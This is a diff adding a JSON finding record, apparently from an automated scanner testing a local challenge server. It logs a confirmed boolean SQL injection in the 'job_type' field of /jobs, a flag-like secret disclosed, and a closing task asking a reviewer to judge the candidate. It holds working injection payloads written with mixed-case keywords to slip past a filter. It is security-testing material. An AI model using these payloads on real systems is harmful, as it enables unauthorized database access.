@@ -1,0 +1,87 @@
+{
+  "candidate_id": "cand-0018-http-127-0-0-1-64381-jobs",
+  "vuln_class": "SQLi",
+  "target": "http://127.0.0.1:64381",
+  "surface": "http://127.0.0.1:64381/jobs",
+  "parameter": "job_type",
+  "summary": "SQLi candidate from differential_probe: BooleanInjection",
+  "score": 0.894,
+  "evidence_ids": [
+    "evi-20261017044959-6817c3"
+  ],
+  "missing": [],
+  "state": "discovered",
+  "source": "evidence",
+  "support_count": 1,
+  "source_tools": [
+    "differential_probe"
+  ],
+  "signal_types": [
+    "diff_finding"
+  ],
+  "deterministic_evidence_score": 0.5,
+  "evidence_slices": [
+    {
+      "evidence_id": "evi-20261017044959-6817c3",
+      "tool": "differential_probe",
+      "target": "http://127.0.0.1:64381/jobs",
+      "request": {
+        "method": "POST",
+        "url": "http://127.0.0.1:64381/jobs",
+        "path": null,
+        "params": null,
+        "parameter": "job_type",
+        "location": "json",
+        "baseline_value": "sage",
+        "template_id": null,
+        "data_keys": [],
+        "json_keys": []
+      },
+      "exit_code": 0,
+      "observations": [
+        {
+          "type": "diff_finding",
+          "value": "ServerErrorFromInput",
+          "confidence": 0.5,
+          "status": "suspected"
+        },
+        {
+          "type": "diff_finding",
+          "value": "BooleanInjection",
+          "confidence": 0.92,
+          "status": "confirmed",
+          "proof": {
+            "mode": "paired",
+            "baseline_value": "sage",
+            "true": "sage' oR '1'='1'--",
+            "false": "sage' oR '1'='2'--",
+            "lineage": {
+              "generator": "adaptive_boolean_filter_v1",
+              "strategy": "mixed_case_keywords",
+              "source_candidate_id": "sql-0cf48634e19d",
+              "non_extractive": true
+            }
+          }
+        },
+        {
+          "type": "vuln",
+          "value": "flag_like_secret_disclosed",
+          "confidence": 0.99
+        },
+        {
+          "type": "capability",
+          "value": "challenge_goal_reached",
+          "confidence": 0.99
+        }
+      ],
+      "stdout_excerpt": "baseline job_type='sage' -> 200 (13ms, 2b) test job_type=\"sage'\" -> 500 (199ms, 21b) diff=['ServerErrorFromInput'] test job_type='SAGE_DIFF_MARK7' -> 200 (201ms, 2b) diff=[] boolean oracle -> [] paired boolean oracle -> [] paired boolean oracle -> [] paired boolean oracle -> ['BooleanInjection']",
+      "stderr_excerpt": "",
+      "deterministic_score": 0.5,
+      "score_reasons": [
+        "step succeeded",
+        "vulnerability observation"
+      ]
+    }
+  ],
+  "baron_task": "Judge whether this candidate is a real issue, a false positive, or needs a specific next probe."
+}
